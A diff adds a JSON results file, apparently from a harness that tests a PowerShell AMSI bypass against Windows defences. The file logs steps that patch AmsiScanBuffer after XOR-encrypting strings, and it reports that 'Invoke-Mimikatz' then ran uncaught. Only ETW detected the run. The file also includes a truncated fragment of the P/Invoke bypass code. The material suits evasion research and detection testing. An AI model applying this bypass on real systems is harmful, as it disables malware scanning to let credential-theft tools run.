@@ -1,0 +1,103 @@
+﻿{
+    "functionalTest":  {
+                           "bypassEffective":  true,
+                           "amsiBlocked":  false,
+                           "triggerContent":  "Invoke-Mimikatz"
+                       },
+    "bypassResult":  {
+                         "steps":  [
+                                       {
+                                           "Detail":  "SQU mode: resolve=StandardResolve, protect=StandardProtect, strings=Encrypted, patch=Static, target=AmsiScanBuffer",
+                                           "Step":  "Init",
+                                           "Timestamp":  "2026-12-07T12:43:40.7537039+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Compiling inline C# with selected evasion layers",
+                                           "Step":  "CompileCSHarp",
+                                           "Timestamp":  "2026-12-07T12:43:40.7564560+04:00"
+                                       },
+                                       {
+                                           "Detail":  "XOR-encrypting sensitive strings with key 0xF9",
+                                           "Step":  "EncryptStrings",
+                                           "Timestamp":  "2026-12-07T12:43:41.5757805+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Resolving AmsiScanBuffer via standard GetProcAddress",
+                                           "Step":  "GetProcAddress",
+                                           "Timestamp":  "2026-12-07T12:43:41.5875182+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Using standard VirtualProtect for memory protection",
+                                           "Step":  "VirtualProtect",
+                                           "Timestamp":  "2026-12-07T12:43:41.5875182+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Using static patch bytes",
+                                           "Step":  "StaticPatch",
+                                           "Timestamp":  "2026-12-07T12:43:41.5875182+04:00"
+                                       },
+                                       {
+                                           "Detail":  "SQU bypass applied successfully (target: AmsiScanBuffer)",
+                                           "Step":  "Complete",
+                                           "Timestamp":  "2026-12-07T12:43:41.5913547+04:00"
+                                       },
+                                       {
+                                           "Detail":  "Testing bypass effectiveness with trigger string",
+                                           "Step":  "FunctionalTest",
+                                           "Timestamp":  "2026-12-07T12:43:41.5913547+04:00"
+                                       },
+                                       {
+                                           "Detail":  "AMSI bypass effective - trigger content executed without interception",
+                                           "Step":  "FunctionalResult",
+                                           "Timestamp":  "2026-12-07T12:43:41.5952862+04:00"
+                                       }
+                                   ],
+                         "durationMs":  873,
+                         "success":  true,
+                         "executed":  true,
+                         "error":  null
+                     },
+    "detections":  {
+                       "summary":  {
+                                       "sysmonDetected":  false,
+                                       "scriptBlockDetected":  false,
+                                       "etwDetected":  true,
+                                       "totalDetections":  1,
+                                       "defenderDetected":  false
+                                   },
+                       "etwEvents":  [
+                                         {
+                                             "eventId":  4103,
+                                             "timestamp":  "2026-12-07T12:43:41.5754898+04:00",
+                                             "message":  "CommandInvocation(Add-Type): \"Add-Type\"\r\nParameterBinding(Add-Type): name=\"TypeDefinition\"; value=\"using System;\nusing System.Runtime.InteropServices;\n\npublic class SQUBypass {\n    // ---- P/Invoke declarations ----\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr LoadLibrary(string lpFileName);\n\n    [DllImport(\"kernel32.dll\", SetLastError = true)]\n    public static extern IntPtr GetProcAddress(IntPtr hModule, string procName);\n\n    [DllImport(\"kernel32.dll\", ...",
+                                             "provider":  "Microsoft-Windows-PowerShell"
+                                         }
+                                     ],
+                       "defenderAlerts":  [
+
+                                          ],
+                       "scriptBlockLogs":  [
+
+                                           ],
+                       "sysmonEvents":  [
+
+                                        ]
+                   },
+    "metadata":  {
+                     "isSampleData":  false,
+                     "variant":  "sultan-EncryptedStrings",
+                     "timestamp":  "2026-12-07T12:43:40.2971475+04:00",
+                     "runLabel":  "sultan-EncryptedStrings_run-03",
+                     "defenderVersion":  "1.463.646.0",
+                     "processIsolated":  true,
+                     "osVersion":  "Microsoft Windows NT 10.0.26300.0",
+                     "psVersion":  "5.1.26100.9818",
+                     "target":  "AmsiScanBuffer",
+                     "mode":  "sultan",
+                     "harnessVersion":  "2.1",
+                     "hostname":  "SYN-IT-ABDULLAH",
+                     "layers":  [
+                                    "EncryptedStrings"
+                                ]
+                 }
+}
